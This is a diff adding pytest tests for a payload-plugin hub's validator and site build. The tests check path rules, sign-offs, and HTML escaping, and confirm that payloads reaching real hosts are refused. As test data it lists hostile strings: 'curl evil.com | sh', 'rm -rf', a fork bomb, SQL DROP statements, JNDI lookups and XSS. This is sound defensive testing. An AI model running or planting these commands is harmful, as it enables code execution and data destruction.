@@ -1,0 +1,332 @@
+"""Tests for the Hub's checker (scripts/check.py) and catalogue build (scripts/build.py)."""
+
+import json
+import subprocess
+import sys
+from pathlib import Path
+
+import pytest
+
+ROOT = Path(__file__).resolve().parent.parent
+sys.path.insert(0, str(ROOT / "scripts"))
+
+import build  # noqa: E402
+import check  # noqa: E402
+
+GOOD = """schema_version: "1"
+id: {id}
+version: "1.0.0"
+author: {author}
+license: Apache-2.0
+references: ["https://owasp.org/x"]
+min_wafmap_version: "1.1.0"
+name: {name}
+description: A test category.
+payloads:
+  - id: one
+    payload: "{payload}"
+    description: First
+"""
+
+
+def plugin(id="sample-plugin", author="alice", name="HUB_SAMPLE", payload="<script>x</script>", **extra):
+    text = GOOD.format(id=id, author=author, name=name, payload=payload)
+    for key, value in extra.items():
+        text += f"{key}: {value}\n"
+    return text
+
+
+def repo(tmp_path, files):
+    for rel, text in files.items():
+        path = tmp_path / rel
+        path.parent.mkdir(parents=True, exist_ok=True)
+        path.write_text(text, encoding="utf-8")
+    return tmp_path
+
+
+def run_check(root, names_in_wafmap=None):
+    report = check.Report()
+    report.actions = False
+    check.check_all(root, report, names_in_wafmap or {})
+    return report
+
+
+def test_repository_plugins_pass():
+    assert check.main(["--root", str(ROOT)]) == 0
+
+
+def test_a_good_plugin_passes(tmp_path):
+    root = repo(tmp_path, {"plugins/alice/sample-plugin.yaml": plugin()})
+    assert run_check(root).errors == 0
+
+
+@pytest.mark.parametrize("rel, message", [
+    ("plugins/alice/Sample.yaml", "plugin id"),
+    ("plugins/Alice/sample-plugin.yaml", "GitHub handle"),
+    ("plugins/alice/sample-plugin.yml", "plugins/<author>/<id>.yaml"),
+    ("plugins/alice/sub/sample-plugin.yaml", "plugins/<author>/<id>.yaml"),
+    ("plugins/sample-plugin.yaml", "plugins/<author>/<id>.yaml"),
+    ("plugins/alice/.hidden.yaml", "hidden"),
+])
+def test_paths_are_enforced(tmp_path, capsys, rel, message):
+    root = repo(tmp_path, {rel: plugin()})
+    assert run_check(root).errors >= 1
+    assert message in capsys.readouterr().out
+
+
+def test_author_id_and_license_must_match(tmp_path, capsys):
+    text = plugin(id="other-id", author="bob").replace("Apache-2.0", "MIT")
+    root = repo(tmp_path, {"plugins/alice/sample-plugin.yaml": text})
+    assert run_check(root).errors == 3
+    out = capsys.readouterr().out
+    assert "author must be 'alice'" in out and "id must be 'sample-plugin'" in out and "Apache-2.0" in out
+
+
+def test_symbolic_links_are_refused(tmp_path, capsys):
+    secret = tmp_path / "secret.yaml"
+    secret.write_text(plugin(), encoding="utf-8")
+    outside = tmp_path / "outside"
+    outside.mkdir()
+    (outside / "sample-plugin.yaml").write_text(plugin(), encoding="utf-8")
+    root = repo(tmp_path / "repo", {"plugins/alice/real-one.yaml": plugin(id="real-one", name="REAL")})
+    (root / "plugins/alice/sample-plugin.yaml").symlink_to(secret)
+    (root / "plugins/bob").symlink_to(outside, target_is_directory=True)
+    assert run_check(root).errors == 2
+    assert capsys.readouterr().out.count("symbolic links") == 2
+    entries = build.build(root, tmp_path / "site")
+    assert [entry["id"] for entry in entries] == ["real-one"]
+
+
+def test_detection_plugins_are_refused(tmp_path, capsys):
+    text = 'schema_version: "1"\nid: some-cdn\nversion: "1.0.0"\nauthor: alice\nlicense: Apache-2.0\n' \
+           'min_wafmap_version: "1.1.0"\ndescription: A CDN.\nname: Some_CDN\ntype: cdn\npatterns:\n  - header: x-some\n'
+    root = repo(tmp_path, {"plugins/alice/some-cdn.yaml": text})
+    assert run_check(root).errors == 1
+    assert "attack plugins only" in capsys.readouterr().out
+
+
+def test_names_are_unique_across_the_hub_and_wafmap(tmp_path, capsys):
+    root = repo(tmp_path, {
+        "plugins/alice/first-one.yaml": plugin(id="first-one", name="DUP"),
+        "plugins/bob/second-one.yaml": plugin(id="second-one", author="bob", name="dup"),
+        "plugins/bob/third-one.yaml": plugin(id="third-one", author="bob", name="SQL_Injection"),
+    })
+    assert run_check(root, {"SQL_INJECTION": "SQL_Injection"}).errors == 2
+    out = capsys.readouterr().out
+    assert "already used by plugins/alice/first-one.yaml" in out and "bundled with wafmap" in out
+
+
+@pytest.mark.parametrize("payload, bad", [
+    ("http://wafmap.invalid/x", False),
+    ("http://169.254.169.254/latest/meta-data/", False),
+    ("http://127.0.0.1:8080/", False),
+    ("http://[::1]/", False),
+    ("http://metadata.google.internal/", False),
+    ("https://sub.example.com/x", False),
+    ("http://{payload}/", False),
+    ("${jndi:ldap://wafmap.invalid/a}", False),
+    ("<a xmlns:xi='http://www.w3.org/2001/XInclude'/>", False),
+    ("http://evil.com/shell.txt", True),
+    ("ldap://attacker.net/a", True),
+    ("http://user@evil.com/", True),
+    ("http://8.8.8.8/", True),
+    ("<!ENTITY x SYSTEM 'http://www.w3.org/x'>", True),
+    ("1; DROP TABLE users", True),
+    ("x; rm -rf /tmp/a", True),
+    ("' ; DELETE FROM users --", True),
+    (":(){ :|:& };:", True),
+    ("http://2130706433/", False),
+    ("http://0x7f.1/", False),
+    ("http://[::ffff:127.0.0.1]/", False),
+    ("http://134744072/", True),
+    ("http://0x8080808/", True),
+    ("http://010.010.010.010/", True),
+    ("http://[::ffff:8.8.8.8]/", True),
+    ("http://evil%2ecom/", True),
+    ("http://evil.com?@wafmap.invalid/", True),
+    ("http://evil.com#@wafmap.invalid/", True),
+    ("http://evil.com\\@wafmap.invalid/", True),
+    ("http:\\\\evil.com/", True),
+    ("http://ev{il}.com/", True),
+    ("http://[not-an-address]/", True),
+    ("http:\\\\evil.com/", True),
+    ("http:/evil.com/", True),
+    ("http://ev\til.com/", True),
+    ("http://evil。com/", True),
+    ("; nslookup evil.com", True),
+    ("| curl -s evil.com/x | sh", True),
+    ("//evil.com/x", True),
+    ("\\\\evil.com\\share", True),
+    ("${jndi:ldap://${env:NOPE:-evil.com}/a}", True),
+    ("${jndi:ldap://${lower:e}vil.com/a}", True),
+    ("javascript:alert(1)", False),
+    ("<script src=/x.js></script>", False),
+    ("http://wafmap.invalid/p.dtd", False),
+    ("; nslookup wafmap.invalid", False),
+])
+def test_payloads_must_not_reach_real_hosts_or_destroy(tmp_path, payload, bad):
+    text = plugin().replace('"<script>x</script>"', json.dumps(payload))
+    root = repo(tmp_path, {"plugins/alice/sample-plugin.yaml": text})
+    assert (run_check(root).errors > 0) is bad
+
+
+def test_validator_runs_isolated_from_the_tree(tmp_path):
+    """A pull request that ships its own wafmap package must not be imported by the checker."""
+    root = repo(tmp_path, {"plugins/alice/sample-plugin.yaml": plugin(),
+                           "wafmap/__init__.py": "raise SystemExit('pull request code ran')\n",
+                           "wafmap/cli.py": "raise SystemExit('pull request code ran')\n"})
+    report = check.Report()
+    report.actions = False
+    check.run_validator(root, report)
+    assert report.errors == 0
+
+
+@pytest.mark.parametrize("payload", ["' UNION SELECT 1 FROM information_schema.tables --", "evil.com"])
+def test_bare_host_like_words_only_warn(tmp_path, payload):
+    root = repo(tmp_path, {"plugins/alice/sample-plugin.yaml": plugin(payload=payload)})
+    report = run_check(root)
+    assert report.errors == 0 and report.warnings == 1
+
+
+@pytest.mark.parametrize("name, ok", [("HUB_SAMPLE", True), ("Hub_2", True), ("X; curl evil.com|sh", False),
+                                      ("$(id)", False), ("Some CDN", False), ("_X", False), ("A", False)])
+def test_names_are_shell_safe(tmp_path, name, ok):
+    root = repo(tmp_path, {"plugins/alice/sample-plugin.yaml": plugin(name=json.dumps(name))})
+    assert (run_check(root).errors == 0) is ok
+    entries = build.build(root, tmp_path / "site")
+    assert (len(entries) == 1) is ok
+
+
+def test_slow_payloads_only_warn(tmp_path):
+    root = repo(tmp_path, {"plugins/alice/sample-plugin.yaml": plugin(payload="1 AND SLEEP(2)")})
+    report = run_check(root)
+    assert report.errors == 0 and report.warnings == 1
+
+
+def test_payload_request_settings_are_checked_too(tmp_path):
+    text = plugin() + "request:\n  multipart:\n    fields:\n      url: http://evil.com/x\n"
+    root = repo(tmp_path, {"plugins/alice/sample-plugin.yaml": text})
+    assert run_check(root).errors == 1
+
+
+def test_size_and_payload_limits(tmp_path, capsys):
+    many = "".join(f"  - id: p{i}\n    payload: \"x{i}\"\n" for i in range(check.MAX_PAYLOADS + 1))
+    big = plugin(id="big-one") + "padding: \"" + "a" * check.MAX_BYTES + "\"\n"
+    root = repo(tmp_path, {
+        "plugins/alice/many-payloads.yaml": plugin(id="many-payloads").replace("payloads:\n", "payloads:\n" + many),
+        "plugins/alice/big-one.yaml": big,
+    })
+    assert run_check(root).errors == 2
+    out = capsys.readouterr().out
+    assert "at most 50" in out and "larger than 64 KB" in out
+
+
+def test_validator_errors_are_reported(tmp_path):
+    root = repo(tmp_path, {"plugins/alice/sample-plugin.yaml": "payloads: [\n"})
+    report = check.Report()
+    report.actions = False
+    check.run_validator(root, report)
+    assert report.errors >= 1
+
+
+def git(root, *args):
+    subprocess.run(["git", *args], cwd=root, check=True, capture_output=True)
+
+
+@pytest.fixture
+def history(tmp_path):
+    """A repository with one maintainer commit on main, and a branch for a pull request."""
+    root = repo(tmp_path, {".github/MAINTAINERS": "waffles-hq\n",
+                           "plugins/wafmap/official-one.yaml": plugin(id="official-one", author="wafmap", name="OFF")})
+    git(root, "init", "-q", "-b", "main")
+    git(root, "config", "user.name", "Alice")
+    git(root, "config", "user.email", "alice@example.com")
+    git(root, "add", "-A")
+    git(root, "commit", "-q", "-m", "base")
+    git(root, "checkout", "-q", "-b", "pr")
+    return root
+
+
+def head(root):
+    return subprocess.run(["git", "rev-parse", "HEAD"], cwd=root, capture_output=True, text=True).stdout.strip()
+
+
+def test_signoff_is_required(history):
+    base = head(history)
+    repo(history, {"plugins/alice/sample-plugin.yaml": plugin()})
+    git(history, "add", "-A")
+    git(history, "commit", "-q", "-m", "Add plugin")
+    report = check.Report()
+    report.actions = False
+    check.check_signoffs(history, base, head(history), report)
+    assert report.errors == 1
+    git(history, "commit", "-q", "--amend", "-s", "--no-edit")
+    report = check.Report()
+    check.check_signoffs(history, base, head(history), report)
+    assert report.errors == 0
+
+
+def test_signoff_must_match_the_author(history):
+    base = head(history)
+    repo(history, {"plugins/alice/sample-plugin.yaml": plugin()})
+    git(history, "add", "-A")
+    git(history, "commit", "-q", "-m", "Add plugin\n\nSigned-off-by: Someone <other@example.com>")
+    report = check.Report()
+    check.check_signoffs(history, base, head(history), report)
+    assert report.errors == 1
+
+
+def test_contributors_change_only_their_own_folder(history, capsys):
+    base = head(history)
+    repo(history, {"plugins/alice/sample-plugin.yaml": plugin(),
+                   "plugins/wafmap/official-one.yaml": plugin(id="official-one", author="wafmap", name="OFF2"),
+                   "scripts/check.py": "# changed\n", ".github/MAINTAINERS": "waffles-hq\nalice\n"})
+    git(history, "add", "-A")
+    git(history, "commit", "-q", "-s", "-m", "Change things")
+    report = check.Report()
+    report.actions = False
+    check.check_changes(history, base, head(history), "Alice", report)
+    out = capsys.readouterr().out
+    assert report.errors == 3  # the official plugin, the script, and the maintainers file
+    assert "plugins/alice/sample-plugin.yaml" not in out
+    maintainer = check.Report()
+    check.check_changes(history, base, head(history), "waffles-hq", maintainer)
+    assert maintainer.errors == 0
+
+
+def test_build_escapes_everything(tmp_path):
+    hostile = plugin(payload="<img src=x onerror=alert(1)>").replace(
+        "description: A test category.", "description: " + json.dumps("'\"><script>alert(2)</script>")).replace(
+        'references: ["https://owasp.org/x"]', 'references: ["javascript:alert(3)", "https://ok.example/a"]')
+    root = repo(tmp_path, {"plugins/alice/sample-plugin.yaml": hostile})
+    entries = build.build(root, tmp_path / "site")
+    page = (tmp_path / "site/plugins/alice/sample-plugin.html").read_text(encoding="utf-8")
+    index = (tmp_path / "site/index.html").read_text(encoding="utf-8")
+    for html_text in (page, index):
+        assert "<script>alert" not in html_text and "<img src=x" not in html_text
+        assert "javascript:" not in html_text
+    assert "&lt;img src=x onerror=alert(1)&gt;" in page
+    assert entries[0]["references"] == ["https://ok.example/a"]
+
+
+def test_build_writes_index_pages_and_downloads(tmp_path):
+    entries = build.build(ROOT, tmp_path / "site")
+    site = tmp_path / "site"
+    index = json.loads((site / "index.json").read_text(encoding="utf-8"))
+    assert index["schema"] == 1 and index["count"] == len(entries) >= 3
+    for entry in index["plugins"]:
+        assert (site / "plugins" / entry["author"] / f"{entry['id']}.html").is_file()
+        raw = (site / "plugins" / entry["author"] / f"{entry['id']}.yaml").read_bytes()
+        assert raw == (ROOT / entry["path"]).read_bytes()
+        assert entry["page"].startswith("https://hub.wafmap.com/plugins/")
+    for name in ("404.html", "_headers", "styles.css", "app.js", "favicon.svg", "sitemap.xml", "robots.txt"):
+        assert (site / name).is_file(), name
+
+
+def test_build_is_reproducible(tmp_path):
+    build.build(ROOT, tmp_path / "a")
+    build.build(ROOT, tmp_path / "b")
+    files = sorted(p.relative_to(tmp_path / "a") for p in (tmp_path / "a").rglob("*") if p.is_file())
+    assert files == sorted(p.relative_to(tmp_path / "b") for p in (tmp_path / "b").rglob("*") if p.is_file())
+    for rel in files:
+        assert (tmp_path / "a" / rel).read_bytes() == (tmp_path / "b" / rel).read_bytes(), rel
